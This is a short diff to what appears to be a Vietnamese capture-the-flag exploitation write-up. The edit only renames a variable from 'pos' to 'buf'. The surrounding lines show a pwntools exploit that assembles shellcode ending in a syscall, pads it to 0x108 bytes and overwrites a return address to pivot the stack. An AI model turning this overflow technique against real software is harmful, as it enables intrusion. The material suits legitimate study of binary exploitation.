@@ -994,7 +994,7 @@ page=0x401000
 Lấy một địa chỉ khác trống để tí nữa thực hiện stack pivot.
 
 ```py
-pos=0x401400
+buf=0x401400
 ```
 
 Thiết lập thanh ghi và gọi syscall:
@@ -1071,7 +1071,7 @@ payload=asm('''
 	syscall
 	''', arch='amd64')
 payload=payload.ljust(0x108,b'a')
-payload+=p64(pos)
+payload+=p64(buf)
 
 p.recvuntil(b'\x00')
 p.send(payload)
